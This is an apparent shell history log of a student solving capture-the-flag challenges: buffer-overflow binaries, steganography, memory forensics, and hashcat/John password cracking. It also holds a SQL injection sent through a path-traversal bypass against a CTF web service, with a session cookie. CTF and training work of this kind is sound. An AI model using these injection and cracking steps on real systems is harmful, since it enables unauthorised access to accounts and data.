+20336	fish	2026-03-31 19:46:19.000000 UTC	git commit -m "Finished both challenges, pwned myself"	yaml	yes	0x7f0903a6054c
+20336	fish	2026-03-31 19:46:30.000000 UTC	cd ret2	yaml	yes	0x7f0903a6059d
+20336	fish	2026-03-31 19:46:34.000000 UTC	cd ret2win	yaml	yes	0x7f0903a605bf
+20336	fish	2026-03-31 19:46:55.000000 UTC	gcc chalWHJ	yaml	yes	0x7f0903a605fb
+20336	fish	2026-03-31 19:47:00.000000 UTC	file chalWHJ	yaml	yes	0x7f0903a60638
+20336	fish	2026-03-31 19:47:03.000000 UTC	file chalWHJ.c	yaml	yes	0x7f0903a60676
+20336	fish	2026-03-31 19:47:06.000000 UTC	gcc chalWHJ.c	yaml	yes	0x7f0903a606b8
+20336	fish	2026-03-31 19:47:22.000000 UTC	mv a.out chalWHJx86	yaml	yes	0x7f0903a606f9
+20336	fish	2026-03-31 19:47:25.000000 UTC	./chalWHJx86	yaml	yes	0x7f0903a6073c
+20336	fish	2026-03-31 19:48:08.000000 UTC	git commit -m "Just added a x86 compiled binary to ret2win"	yaml	yes	0x7f0903a60763
+20336	fish	2026-04-02 16:39:15.000000 UTC	cd CTFChallenges.rep/	yaml	yes	0x7f0903a607b9
+20336	fish	2026-04-02 16:39:30.000000 UTC	rm -rf CTFCh*	yaml	yes	0x7f0903a6080b
+20336	fish	2026-04-02 16:39:45.000000 UTC	cd ret2libc	yaml	yes	0x7f0903a60833
+20336	fish	2026-04-02 16:41:47.000000 UTC	gdb vulnerableConsole	yaml	yes	0x7f0903a60871
+20336	fish	2026-04-02 17:30:37.000000 UTC	gcc -m32 -fPIE -pie -Wl,-z,relro -Wl,-z,now -fstack-protector-strong -o vulnerableConsole ret2libc.c	yaml	yes	0x7f0903a608c2
+20336	fish	2026-04-02 17:36:34.000000 UTC	q	yaml	yes	0x7f0903a60973
+20336	fish	2026-04-02 17:37:03.000000 UTC	git restore	yaml	yes	0x7f0903a6098f
+20336	fish	2026-04-02 17:37:07.000000 UTC	git restore ./	yaml	yes	0x7f0903a609b5
+20336	fish	2026-04-02 17:41:12.000000 UTC	https://github.com/braidena/CyberGroupProject.git	yaml	yes	0x7f0903a609f0
+20336	fish	2026-04-02 17:41:18.000000 UTC	git clone https://github.com/braidena/CyberGroupProject.git	yaml	yes	0x7f0903a60a3c
+20336	fish	2026-04-07 16:26:32.000000 UTC	vim iot_console.c	yaml	yes	0x7f0903a60a92
+20336	fish	2026-04-07 16:57:17.000000 UTC	gcc -o iot_console iot_console.c -no-pie -fno-stack-protector -g -O0	yaml	yes	0x7f0903a60abe
+20336	fish	2026-04-07 16:57:51.000000 UTC	git commit -m "Added console with all its bugs, need to write pwn script next"	yaml	yes	0x7f0903a60b3a
+20336	fish	2026-04-09 17:56:33.000000 UTC	cp ../CTFChallenges/ret2libc/pwnLibC.py ./	yaml	yes	0x7f0903a60ba3
+20336	fish	2026-04-09 18:10:32.000000 UTC	mv pwnLibC.py pwnIot_console.py	yaml	yes	0x7f0903a60c25
+20336	fish	2026-04-09 18:29:52.000000 UTC	gcc -o iot_console iot_console.c \-no-pie -fno-stack-protector -g -O0	yaml	yes	0x7f0903a60c79
+20336	fish	2026-04-09 18:39:46.000000 UTC	git add ./	yaml	yes	0x7f0903a60d09
+20336	fish	2026-04-09 18:40:33.000000 UTC	git commit -m "Removed memcpy bug, would just make presentation confusing, also added pwntools script with explanations for UAF"	yaml	yes	0x7f0903a60d40
+20336	fish	2026-04-09 18:41:15.000000 UTC	gcc -o iot_console_hardened iot_console.c \-fstack-protector-all -D_FORTIFY_SOURCE=2 \-pie -fPIE -Wformat -Wformat-security -O2	yaml	yes	0x7f0903a60ddb
+20336	fish	2026-04-09 18:47:34.000000 UTC	git commit -m "Added the compile lines"	yaml	yes	0x7f0903a60e94
+20336	fish	2026-04-09 18:50:29.000000 UTC	python3 pwnIot_console.py	yaml	yes	0x7f0903a60ed6
+20336	fish	2026-04-10 17:36:44.000000 UTC	mv ~/Downloads/bread ./	yaml	yes	0x7f0903a60f2b
+20336	fish	2026-04-10 17:36:46.000000 UTC	file bread	yaml	yes	0x7f0903a60f87
+20336	fish	2026-04-10 17:51:04.000000 UTC	mv ~/Downloads/liber8eze ./	yaml	yes	0x7f0903a60fc1
+20336	fish	2026-04-10 17:51:09.000000 UTC	strings liber8eze	yaml	yes	0x7f0903a61025
+20336	fish	2026-04-10 17:52:09.000000 UTC	strings liber8eze > liber.txt	yaml	yes	0x7f0903a6106a
+20336	fish	2026-04-10 17:52:11.000000 UTC	cat liber	yaml	yes	0x7f0903a610bb
+20336	fish	2026-04-10 17:52:13.000000 UTC	cat liber.txt	yaml	yes	0x7f0903a610df
+20336	fish	2026-04-10 17:53:31.000000 UTC	chmod +x liber8eze	yaml	yes	0x7f0903a61120
+20336	fish	2026-04-10 17:53:33.000000 UTC	./liber8eze	yaml	yes	0x7f0903a61166
+20336	fish	2026-04-10 17:54:43.000000 UTC	file liber8eze	yaml	yes	0x7f0903a6118c
+20336	fish	2026-04-10 17:55:27.000000 UTC	elf	yaml	yes	0x7f0903a611ce
+20336	fish	2026-04-10 17:55:30.000000 UTC	readelf	yaml	yes	0x7f0903a611ec
+20336	fish	2026-04-10 17:55:33.000000 UTC	readelf liber8eze	yaml	yes	0x7f0903a6120e
+20336	fish	2026-04-10 17:55:40.000000 UTC	readelf -h liber8eze	yaml	yes	0x7f0903a61253
+20336	fish	2026-04-10 18:23:54.000000 UTC	strings -t x /mnt/user-data/uploads/liber.txt | grep -i "unknown\|command\|LIBER8"	yaml	yes	0x7f0903a6129b
+20336	fish	2026-04-10 20:28:42.000000 UTC	curl https://github.com/GN-sudo-del/theGoillot/commit/6ea5c35.patch	yaml	yes	0x7f0903a6130a
+20336	fish	2026-04-11 14:25:14.000000 UTC	cd NCL.rep/ls	yaml	yes	0x7f0903a61368
+20336	fish	2026-04-11 14:25:25.000000 UTC	strings bread | grep sky	yaml	yes	0x7f0903a61390
+20336	fish	2026-04-11 14:25:28.000000 UTC	strings bread | grep	yaml	yes	0x7f0903a613d8
+20336	fish	2026-04-11 14:25:30.000000 UTC	strings bread	yaml	yes	0x7f0903a6141c
+20336	fish	2026-04-11 14:54:17.000000 UTC	hashcat	yaml	yes	0x7f0903a61459
+20336	fish	2026-04-11 14:56:17.000000 UTC	cat mcc.csv	yaml	yes	0x7f0903a6147b
+20336	fish	2026-04-11 14:57:47.000000 UTC	tar -xf rockyou.txt.gz	yaml	yes	0x7f0903a614b8
+20336	fish	2026-04-11 14:57:52.000000 UTC	cat rockyou.txt.gz	yaml	yes	0x7f0903a61507
+20336	fish	2026-04-11 14:57:58.000000 UTC	unzip rockyou.txt.gz	yaml	yes	0x7f0903a61552
+20336	fish	2026-04-11 14:58:30.000000 UTC	gunzip rockyou.txt.gz	yaml	yes	0x7f0903a6159f
+20336	fish	2026-04-11 14:58:36.000000 UTC	hashcat -h	yaml	yes	0x7f0903a615ed
+20336	fish	2026-04-11 14:58:42.000000 UTC	vim passwords.txt	yaml	yes	0x7f0903a61612
+20336	fish	2026-04-11 14:59:42.000000 UTC	OpenCL	yaml	yes	0x7f0903a6163e
+20336	fish	2026-04-11 15:00:41.000000 UTC	sudo dnf install intel-compute-runtime	yaml	yes	0x7f0903a6165f
+20336	fish	2026-04-11 15:04:22.000000 UTC	sudo usermod -aG render $USER	yaml	yes	0x7f0903a616a0
+20336	fish	2026-04-11 15:05:31.000000 UTC	sudo dnf install ocl-icd intel-compute-runtime intel-media-driver clinfo	yaml	yes	0x7f0903a616d8
+20336	fish	2026-04-11 15:05:51.000000 UTC	sudo dnf install clinfo	yaml	yes	0x7f0903a6173b
+20336	fish	2026-04-11 15:05:59.000000 UTC	hashcat -I	yaml	yes	0x7f0903a6176d
+20336	fish	2026-04-11 15:06:12.000000 UTC	cd ~/Downloads/	yaml	yes	0x7f0903a61792
+20336	fish	2026-04-11 15:06:16.000000 UTC	hashcat -a 0 passwords.txt rockyou.txt	yaml	yes	0x7f0903a617d8
+20336	fish	2026-04-11 15:08:17.000000 UTC	hashcat -a 0 -m 900 passwords.txt rockyou.txt	yaml	yes	0x7f0903a61848
+20336	fish	2026-04-11 15:09:54.000000 UTC	hashcat -a 0 -m 0 passwords.txt rockyou.txt	yaml	yes	0x7f0903a618bf
+20336	fish	2026-04-11 15:17:58.000000 UTC	hashcat -m 0 -a 0 hashes.txt rockyou.txt -r /usr/share/hashcat/rules/best64.rule	yaml	yes	0x7f0903a61934
+20336	fish	2026-04-11 15:19:50.000000 UTC	hashcat -m 0 -a 0 passwords.txt rockyou.txt -r best64.rule	yaml	yes	0x7f0903a619ba
+20336	fish	2026-04-11 15:20:53.000000 UTC	hashcat -m 0 -a 0 passwords.txt rockyou.txt -r best64.rule --show	yaml	yes	0x7f0903a61a50
+20336	fish	2026-04-11 18:21:53.000000 UTC	mv ~/Downloads/modified_binary ./	yaml	yes	0x7f0903a61aed
+20336	fish	2026-04-11 18:21:59.000000 UTC	mv ~/Downloads/original_binary ./	yaml	yes	0x7f0903a61b5d
+20336	fish	2026-04-11 18:22:01.000000 UTC	file original_binary	yaml	yes	0x7f0903a61bcd
+20336	fish	2026-04-11 18:22:13.000000 UTC	hexdump original_binary	yaml	yes	0x7f0903a61c1b
+20336	fish	2026-04-11 18:22:31.000000 UTC	strings original_binary	yaml	yes	0x7f0903a61c6c
+20336	fish	2026-04-11 18:23:34.000000 UTC	binwalk	yaml	yes	0x7f0903a61cbd
+20336	fish	2026-04-11 18:23:50.000000 UTC	binwalk modified_binary	yaml	yes	0x7f0903a61cdf
+20336	fish	2026-04-11 18:24:31.000000 UTC	binwalk --hlep	yaml	yes	0x7f0903a61d30
+20336	fish	2026-04-11 18:24:34.000000 UTC	binwalk --help]	yaml	yes	0x7f0903a61d59
+20336	fish	2026-04-11 18:24:54.000000 UTC	objdump modified_binary	yaml	yes	0x7f0903a61d83
+20336	fish	2026-04-11 18:25:06.000000 UTC	binwalk -e modified_binary ./	yaml	yes	0x7f0903a61dd4
+20336	fish	2026-04-11 18:26:51.000000 UTC	strings modified_binary	yaml	yes	0x7f0903a61e34
+20336	fish	2026-04-11 18:26:57.000000 UTC	strings modified_binary | grep SKY	yaml	yes	0x7f0903a61e85
+20336	fish	2026-04-11 18:27:29.000000 UTC	binwalk -e modified_binary -c ./	yaml	yes	0x7f0903a61ee1
+20336	fish	2026-04-11 18:27:35.000000 UTC	binwalk --h	yaml	yes	0x7f0903a61f44
+20336	fish	2026-04-11 18:27:37.000000 UTC	binwalk --hlp	yaml	yes	0x7f0903a61f6a
+20336	fish	2026-04-11 18:28:03.000000 UTC	binwalk -D modified_binary	yaml	yes	0x7f0903a61f92
+20336	fish	2026-04-11 18:28:22.000000 UTC	binwalk -e -C ./  modified_binary	yaml	yes	0x7f0903a61fe6
+20336	fish	2026-04-11 18:29:28.000000 UTC	binwalk -Mve modified_binary	yaml	yes	0x7f0903a6204a
+20336	fish	2026-04-11 18:29:43.000000 UTC	objdump --help	yaml	yes	0x7f0903a620a0
+20336	fish	2026-04-11 18:29:54.000000 UTC	binwalk --help	yaml	yes	0x7f0903a620c9
+20336	fish	2026-04-11 18:31:10.000000 UTC	binwalk -e modified_binary	yaml	yes	0x7f0903a620f2
+20336	fish	2026-04-11 18:31:51.000000 UTC	# Skip the first 18752 bytes and save the rest as a .jpg
+dd if=modified_binary of=hidden_image.jpg bs=1 skip=18752	yaml	yes	0x7f0903a62146
+20336	fish	2026-04-11 18:31:56.000000 UTC	open hidden_image.jpg	yaml	yes	0x7f0903a621d4
+20336	fish	2026-04-11 18:34:51.000000 UTC	file	yaml	yes	0x7f0903a62224
+20336	fish	2026-04-11 18:34:53.000000 UTC	file hidden_image.jpg	yaml	yes	0x7f0903a62243
+20336	fish	2026-04-11 18:34:57.000000 UTC	binwalk hidden_image.jpg	yaml	yes	0x7f0903a62293
+20336	fish	2026-04-11 18:35:48.000000 UTC	exiftool hidden_image.jpg
+strings hidden_image.jpg | tail -n 20	yaml	yes	0x7f0903a622e6
+20336	fish	2026-04-11 18:36:32.000000 UTC	strings hidden_image.jpg	yaml	yes	0x7f0903a62378
+20336	fish	2026-04-11 18:37:54.000000 UTC	steghide extract -sf hidden_image.jpg	yaml	yes	0x7f0903a623cb
+20336	fish	2026-04-11 18:38:00.000000 UTC	open high.jpg	yaml	yes	0x7f0903a6242b
+20336	fish	2026-04-11 18:38:41.000000 UTC	mv ~/Downloads/Cache0000.bin ./	yaml	yes	0x7f0903a6246b
+20336	fish	2026-04-11 18:39:33.000000 UTC	bcm-tools	yaml	yes	0x7f0903a624d7
+20336	fish	2026-04-11 18:41:23.000000 UTC	git clone https://github.com/ANSSI-FR/bmc-tools.git	yaml	yes	0x7f0903a624fb
+20336	fish	2026-04-11 18:41:52.000000 UTC	python3 bmc-tools/bmc-tools.py -s Cache0000.bin	yaml	yes	0x7f0903a62549
+20336	fish	2026-04-11 18:41:57.000000 UTC	python3 bmc-tools/bmc-tools.py -s Cache0000.bin -d ./	yaml	yes	0x7f0903a625cd
+20336	fish	2026-04-11 18:43:18.000000 UTC	rm -rf *.bmp	yaml	yes	0x7f0903a62660
+20336	fish	2026-04-11 18:43:39.000000 UTC	# This will create a large collage image named 'Cache0000.bin.bmp'
+python3 ../bmc-tools/bmc-tools.py -s ../Cache0000.bin -d ./ -b	yaml	yes	0x7f0903a62687
+20336	fish	2026-04-11 18:44:14.000000 UTC	open Cache0000.bin_collage.bmp	yaml	yes	0x7f0903a6276d
+20336	fish	2026-04-11 19:07:29.000000 UTC	rm -rf forensics/	yaml	yes	0x7f0903a627cf
+20336	fish	2026-04-11 19:07:38.000000 UTC	mv ~/Downloads/calc.DMP ./	yaml	yes	0x7f0903a62815
+20336	fish	2026-04-11 19:09:33.000000 UTC	pip install volatility3	yaml	yes	0x7f0903a62877
+20336	fish	2026-04-11 19:09:51.000000 UTC	pipx install volatility3	yaml	yes	0x7f0903a628a9
+20336	fish	2026-04-11 19:10:11.000000 UTC	pip uninstall volatility3	yaml	yes	0x7f0903a628dc
+20336	fish	2026-04-11 19:10:25.000000 UTC	git clone https://github.com/volatilityfoundation/volatility3.git
+cd volatility3/
+python3 -m venv venv && . venv/bin/activate
+pip install -e ".[dev]"	yaml	yes	0x7f0903a62910
+20336	fish	2026-04-11 19:11:38.000000 UTC	vol.py	yaml	yes	0x7f0903a629c3
+20336	fish	2026-04-11 19:12:21.000000 UTC	python3 volatility3/vol.py calc.DMP windows.dlllist	yaml	yes	0x7f0903a629e4
+20336	fish	2026-04-11 19:13:19.000000 UTC	pip install --upgrade volatility3	yaml	yes	0x7f0903a62a63
+20336	fish	2026-04-11 19:13:37.000000 UTC	python3 volatility3/vol.py -f calc.DMP windows.dlllist	yaml	yes	0x7f0903a62aba
+20336	fish	2026-04-11 19:14:09.000000 UTC	python3 volatility3/vol.py -v -f calc.DMP windows.dlllist	yaml	yes	0x7f0903a62b3c
+20336	fish	2026-04-11 19:14:51.000000 UTC	# Look for any .dll inside a user directory (not C:\Windows)
+strings -a calc.DMP | grep -i "\.dll" | grep -v "C:\\Windows"	yaml	yes	0x7f0903a62bc1
+20336	fish	2026-04-11 19:16:25.000000 UTC	vim results.txt	yaml	yes	0x7f0903a62c73
+20336	fish	2026-04-11 19:17:40.000000 UTC	grep "Private\\" results.txt	yaml	yes	0x7f0903a62c9d
+20336	fish	2026-04-11 19:18:03.000000 UTC	grep "Private\
+" results.txt	yaml	yes	0x7f0903a62cf1
+20336	fish	2026-04-11 19:18:08.000000 UTC	grep "Private" results.txt	yaml	yes	0x7f0903a62d45
+20336	fish	2026-04-11 19:18:37.000000 UTC	rm -rf results.txt	yaml	yes	0x7f0903a62d95
+20336	fish	2026-04-11 19:18:54.000000 UTC	strings Cache0000.bin > resultsAllStrings.txt	yaml	yes	0x7f0903a62ddd
+20336	fish	2026-04-11 19:19:00.000000 UTC	cat resultsAllStrings.txt	yaml	yes	0x7f0903a62e42
+20336	fish	2026-04-11 19:19:14.000000 UTC	strings calc.DMP > resultsAllStrings.txt	yaml	yes	0x7f0903a62e9b
+20336	fish	2026-04-11 19:20:19.000000 UTC	cat resultsAllStrings.txt | grep Private	yaml	yes	0x7f0903a62ef6
+20336	fish	2026-04-11 19:21:06.000000 UTC	strings -t x liber.txt | grep -i "unknown\|command\|LIBER8"	yaml	yes	0x7f0903a62f5e
+20336	fish	2026-04-11 19:21:22.000000 UTC	strings -t x liber.txt | grep -i "Vendor"	yaml	yes	0x7f0903a62fcf
+20336	fish	2026-04-11 19:21:29.000000 UTC	strings -t x liber.txt | grep "Vendor"	yaml	yes	0x7f0903a6302c
+20336	fish	2026-04-11 19:21:38.000000 UTC	strings -t x resultsAllStrings.txt | grep "Vendor"	yaml	yes	0x7f0903a63086
+20336	fish	2026-04-11 19:21:56.000000 UTC	strings -t x calc.DMP | grep "Vendor"	yaml	yes	0x7f0903a630f8
+20336	fish	2026-04-11 19:22:40.000000 UTC	cat resultsAllStrings.txt | grep NCL	yaml	yes	0x7f0903a63150
+20336	fish	2026-04-11 19:22:43.000000 UTC	cat resultsAllStrings.txt | grep SKY	yaml	yes	0x7f0903a631b4
+20336	fish	2026-04-11 19:31:43.000000 UTC	python3 vol.py -f dump.dmp windows.dlllist | grep stage2	yaml	yes	0x7f0903a63218
+20336	fish	2026-04-11 19:33:58.000000 UTC	strings -a -t d calc.DMP | grep VendorWireInstructions	yaml	yes	0x7f0903a6326b
+20336	fish	2026-04-11 19:35:20.000000 UTC	# Download the Windows symbol pack
+wget https://downloads.volatilityfoundation.org/volatility3/symbols/windows.zip
+
+# Unzip it into the Vol3 symbols directory
+unzip windows.zip -d /path/to/volatility3/volatility3/symbols/	yaml	yes	0x7f0903a632d4
+20336	fish	2026-04-11 19:36:45.000000 UTC	unzip windows.zip -d volatility3/test/plugins/windows/	yaml	yes	0x7f0903a633d0
+20336	fish	2026-04-11 19:37:40.000000 UTC	unzip windows.zip -d volatility3/volatility3/symbols/	yaml	yes	0x7f0903a63464
+20336	fish	2026-04-11 19:38:46.000000 UTC	python3 volatility3/vol.py -f calc.DMP windows.dlllist | grep stage2	yaml	yes	0x7f0903a634f6
+20336	fish	2026-04-11 19:45:27.000000 UTC	ls volatility3/volatility3/symbols/windows/	yaml	yes	0x7f0903a63586
+20336	fish	2026-04-11 19:46:36.000000 UTC	pip install minidump	yaml	yes	0x7f0903a63604
+20336	fish	2026-04-11 19:53:29.000000 UTC	rm solve.py	yaml	yes	0x7f0903a63633
+20336	fish	2026-04-11 19:53:32.000000 UTC	vim solve.py	yaml	yes	0x7f0903a63671
+20336	fish	2026-04-12 00:55:03.000000 UTC	curl -s "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public/search?s="	yaml	yes	0x7f0903a636b0
+20336	fish	2026-04-12 00:55:22.000000 UTC	curl -s "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public/search?s=a"	yaml	yes	0x7f0903a6372c
+20336	fish	2026-04-12 00:55:29.000000 UTC	curl -s "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public/search?s=%25"	yaml	yes	0x7f0903a637a9
+20336	fish	2026-04-12 00:58:11.000000 UTC	curl -s -X POST "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public/reverse-search" -H "Content-Type: application/json" -d '{"url": "http://example.com"}'	yaml	yes	0x7f0903a63828
+20336	fish	2026-04-12 00:58:16.000000 UTC	curl -s -X POST "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public/reverse" -H "Content-Type: application/json" -d '{"url": "http://example.com"}'	yaml	yes	0x7f0903a638f8
+20336	fish	2026-04-12 00:58:22.000000 UTC	curl -sv "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public/" 2>&1	yaml	yes	0x7f0903a639c1
+20336	fish	2026-04-12 00:59:34.000000 UTC	curl -s "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public../admin"	yaml	yes	0x7f0903a63a3a
+20336	fish	2026-04-12 01:01:16.000000 UTC	# Create the SQLi payload (must be ≤100 bytes to skip base64 encoding)
+echo -n "'' OR 1=1--" > sqli.txt
+
+# Fire it through the off-by-slash bypass + SQLi
+curl -s -X POST \
+  "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public../admin/reverse-search" \
+  -b "session=c8b96692-e8d7-4176-b51d-10b0076746ad" \
+  -F "image-query=@sqli.txt"	yaml	yes	0x7f0903a63ab4
+20336	fish	2026-04-12 01:01:22.000000 UTC	# Extract and decode the image (replace BASE64DATA with what comes back)
+echo "BASE64DATA" | base64 -d > flag.png	yaml	yes	0x7f0903a63c44
+20336	fish	2026-04-12 01:01:52.000000 UTC	cat sqli.txt	yaml	yes	0x7f0903a63cd1
+20336	fish	2026-04-12 01:02:12.000000 UTC	# Create the SQLi payload (must be ≤100 bytes to skip base64 encoding)
+echo -n "'' OR 1=1--" > sqli.txt
+
+# Fire it through the off-by-slash bypass + SQLi
+curl -s -X POST \
+  "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public../admin/reverse-search" \
+  -b "session=c8b96692-e8d7-4176-b51d-10b0076746ad" \
+  -F "image-query=@sqli.txt" | base64 -d > flag.png	yaml	yes	0x7f0903a63d10
+20336	fish	2026-04-12 01:02:20.000000 UTC	rm flag.png	yaml	yes	0x7f0903a63eb7
+20336	fish	2026-04-12 01:03:02.000000 UTC	echo -n "'' OR 1=1--" > sqli.txt	yaml	yes	0x7f0903a63ef5
+20336	fish	2026-04-12 01:03:05.000000 UTC	curl -s -X POST \
+  "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public../admin/reverse-search" \
+  -b "session=c8b96692-e8d7-4176-b51d-10b0076746ad" \
+  -F "image-query=@sqli.txt"	yaml	yes	0x7f0903a63f30
+20336	fish	2026-04-12 01:03:18.000000 UTC	curl -s -X POST \
+  "https://00883fd6f42ca4471daf12c6693ca01a-filestore.web.cityinthe.cloud/public../admin/reverse-search" \
+  -b "session=c8b96692-e8d7-4176-b51d-10b0076746ad" \
+  -F "image-query=@sqli.txt" \
+  | python3 -c "
+import sys, json, base64
+data = json.load(sys.stdin)
+b64 = data['results'][0]['values'][0][0]
+open('flag.png', 'wb').write(base64.b64decode(b64))
+print('Saved to flag.png')
+"	yaml	yes	0x7f0903a64020
+20336	fish	2026-04-12 01:03:21.000000 UTC	open flag.png	yaml	yes	0x7f0903a641da
+20336	fish	2026-04-12 01:08:47.000000 UTC	curl -s "https://00914aeaf435d17b1db667fa6925d526-jsvault.web.cityinthe.cloud/"	yaml	yes	0x7f0903a6421a
+20336	fish	2026-04-12 01:09:00.000000 UTC	curl -s "https://00914aeaf435d17b1db667fa6925d526-jsvault.web.cityinthe.cloud/vault.js"	yaml	yes	0x7f0903a64284
+20336	fish	2026-04-12 01:09:28.000000 UTC	curl -s "https://00914aeaf435d17b1db667fa6925d526-jsvault.web.cityinthe.cloud/" | grep -Eo 'src="[^"]*"|href="[^"]*"|fetch\([^)]*\)|XMLHttpRequest|\.get\([^)]*\)'	yaml	yes	0x7f0903a642f6
+20336	fish	2026-04-12 01:20:19.000000 UTC	pip install crypto	yaml	yes	0x7f0903a643b8
+20336	fish	2026-04-12 01:21:04.000000 UTC	pip install pycryptodome	yaml	yes	0x7f0903a643e5
+20336	fish	2026-04-12 01:21:21.000000 UTC	nc services.cityinthe.cloud 9999	yaml	yes	0x7f0903a64418
+20336	fish	2026-04-12 01:22:14.000000 UTC	rm crypto.py	yaml	yes	0x7f0903a64453
+20336	fish	2026-04-12 01:22:16.000000 UTC	vim crypto.py	yaml	yes	0x7f0903a64493
+20336	fish	2026-04-12 01:22:20.000000 UTC	python3 crypto.py	yaml	yes	0x7f0903a644bb
+20336	fish	2026-04-12 02:16:32.000000 UTC	sudo dnf install john	yaml	yes	0x7f0903a64500
+20336	fish	2026-04-12 02:16:48.000000 UTC	john	yaml	yes	0x7f0903a64530
+20336	fish	2026-04-12 02:17:19.000000 UTC	sudo dnf install zip2john	yaml	yes	0x7f0903a6454f
+20336	fish	2026-04-12 02:17:28.000000 UTC	zip2john	yaml	yes	0x7f0903a64583
+20336	fish	2026-04-12 02:18:07.000000 UTC	find / -name "zip2john" 2>/dev/null	yaml	yes	0x7f0903a645a6
+20336	fish	2026-04-12 02:18:18.000000 UTC	z2j	yaml	yes	0x7f0903a645f5
+20336	fish	2026-04-12 02:18:29.000000 UTC	sudo dnf install openssl-devel
+git clone https://github.com/openwall/john.git
+cd john/src && ./configure && make
+# zip2john will be at ../run/zip2john	yaml	yes	0x7f0903a64613
+20336	fish	2026-04-12 02:27:10.000000 UTC	zip2john archive.zip > zip.hash	yaml	yes	0x7f0903a646c7
+20336	fish	2026-04-12 02:28:22.000000 UTC	mv ~/Downloads/to-upload.txt ./	yaml	yes	0x7f0903a64701
+20336	fish	2026-04-12 02:29:10.000000 UTC	base64 -d to-upload.txt > archive.zip	yaml	yes	0x7f0903a6476d
+20336	fish	2026-04-12 02:29:13.000000 UTC	~/john/run/zip2john archive.zip > zip.hash	yaml	yes	0x7f0903a647ca
+20336	fish	2026-04-12 02:30:23.000000 UTC	john --wordlist ~/Downloads/rockyou.txt zip.hash	yaml	yes	0x7f0903a6480f
+20336	fish	2026-04-12 02:30:32.000000 UTC	john --wordlist=~/Downloads/rockyou.txt zip.hash	yaml	yes	0x7f0903a64890
+20336	fish	2026-04-12 02:30:43.000000 UTC	cat zip.hash	yaml	yes	0x7f0903a648f3
+20336	fish	2026-04-12 02:31:29.000000 UTC	john --wordlist=filtered.txt zip.hash	yaml	yes	0x7f0903a64932
+20336	fish	2026-04-12 02:31:49.000000 UTC	john --format=pkzip --wordlist=~/Downloads/rockyou.txt zip.hash	yaml	yes	0x7f0903a6498a
+20336	fish	2026-04-12 02:32:23.000000 UTC	ls ~/Downloads/	yaml	yes	0x7f0903a649fc
+20336	fish	2026-04-12 02:32:47.000000 UTC	~/john/run/john --format=pkzip --wordlist="~/Downloads/rockyou.txt" zip.hash	yaml	yes	0x7f0903a64a42
+20336	fish	2026-04-12 02:33:09.000000 UTC	~/john/run/john --format=pkzip --wordlist=~/Downloads/rockyou.txt zip.hash	yaml	yes	0x7f0903a64ac1
+20336	fish	2026-04-12 02:33:22.000000 UTC	~/john/run/john --format=pkzip --wordlist=/home/braidenames/Downloads/rockyou.txt zip.hash	yaml	yes	0x7f0903a64b3e
+20336	fish	2026-04-12 02:34:12.000000 UTC	unzip -P 123qwe!@#QWE archive.zip	yaml	yes	0x7f0903a64bcb
+20336	fish	2026-04-12 02:34:14.000000 UTC	cd to-upload/	yaml	yes	0x7f0903a64c22
+20336	fish	2026-04-12 02:34:29.000000 UTC	~/john/run/7z2john to-upload/flag.7z > 7z.hash
+~/john/run/john --wordlist=/home/braidenames/Downloads/rockyou.txt 7z.hash	yaml	yes	0x7f0903a64c64
+20336	fish	2026-04-12 02:34:54.000000 UTC	ls ~/john/run/	yaml	yes	0x7f0903a64cf9
+20336	fish	2026-04-12 02:35:20.000000 UTC	ls ~/john/run/john	yaml	yes	0x7f0903a64d3d
+20336	fish	2026-04-12 02:35:41.000000 UTC	ls ~/john/run/ | grep john	yaml	yes	0x7f0903a64d89
+20336	fish	2026-04-12 02:35:56.000000 UTC	ls ~/john/run/ | grep 7z	yaml	yes	0x7f0903a64dd9
+20336	fish	2026-04-12 02:36:04.000000 UTC	~/john/run/7z2john.pl to-upload/flag.7z > 7z.hash
+~/john/run/john --wordlist=/home/braidenames/Downloads/rockyou.txt 7z.hash	yaml	yes	0x7f0903a64e27
+20336	fish	2026-04-12 02:36:39.000000 UTC	sudo dnf install perl-Compress-Raw-Lzma
+~/john/run/7z2john.pl to-upload/flag.7z > 7z.hash
+~/john/run/john --wordlist=/home/braidenames/Downloads/rockyou.txt 7z.hash	yaml	yes	0x7f0903a64ebf
+20336	fish	2026-04-12 02:37:06.000000 UTC	sudo dnf install perl-Compress-Raw-Lzma
+~/john/run/7z2john.pl flag.7z > 7z.hash
+~/john/run/john --wordlist=/home/braidenames/Downloads/rockyou.txt 7z.hash	yaml	yes	0x7f0903a64f97
+20336	fish	2026-04-12 02:39:06.000000 UTC	grep -P '^(?=.*[a-z])(?=.*[A-Z])(?=.*\d)(?=.*[\W_]).{8,}$' ~/Downloads/rockyou.txt > filtered.txt	yaml	yes	0x7f0903a65073
+20336	fish	2026-04-12 02:39:17.000000 UTC	sudo dnf install perl-Compress-Raw-Lzma
+~/john/run/7z2john.pl flag.7z > 7z.hash
+~/john/run/john --wordlist=filtered.txt 7z.hash	yaml	yes	0x7f0903a65118
+20336	fish	2026-04-12 03:06:57.000000 UTC	open MyFavBand.jpg	yaml	yes	0x7f0903a651d9
+20336	fish	2026-04-12 03:08:38.000000 UTC	open ClassBestie.png	yaml	yes	0x7f0903a65223
+20336	fish	2026-04-12 03:09:08.000000 UTC	./ClassBestie.png	yaml	yes	0x7f0903a65271
+20336	fish	2026-04-12 03:09:15.000000 UTC	readelf ClassBestie.png	yaml	yes	0x7f0903a6529d
+20336	fish	2026-04-12 03:09:19.000000 UTC	readelf -h ClassBestie.png	yaml	yes	0x7f0903a652ee
+20336	fish	2026-04-12 03:09:23.000000 UTC	file ClassBestie.png	yaml	yes	0x7f0903a65342
+20336	fish	2026-04-12 03:10:36.000000 UTC	vim wordPy.py	yaml	yes	0x7f0903a65390
+20336	fish	2026-04-12 03:10:39.000000 UTC	python3 wordPy.py	yaml	yes	0x7f0903a653b8
